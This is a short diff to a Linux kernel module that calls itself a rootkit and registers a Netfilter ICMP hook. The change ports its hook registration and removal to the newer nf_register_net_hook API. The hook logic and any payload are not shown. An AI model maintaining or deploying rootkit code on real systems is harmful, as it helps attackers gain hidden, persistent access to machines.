@@ -149,7 +149,7 @@ static struct nf_hook_ops icmp_hook_ops = {
 static int __init rootkit_init(void)
 {
     /* Register the Netfilter hook */
-    nf_register_hook(&icmp_hook_ops);
+    nf_register_net_hook(&init_net, &icmp_hook_ops);
 
     /* Log to kernel messages (check with: dmesg) */
     printk(KERN_INFO "rootkit: module loaded, ICMP hook active\n");
@@ -166,7 +166,7 @@ static int __init rootkit_init(void)
 static void __exit rootkit_exit(void)
 {
     /* Unregister the Netfilter hook - clean up */
-    nf_unregister_hook(&icmp_hook_ops);
+    nf_unregister_net_hook(&init_net, &icmp_hook_ops);
 
     printk(KERN_INFO "rootkit: module unloaded, ICMP hook removed\n");
 }
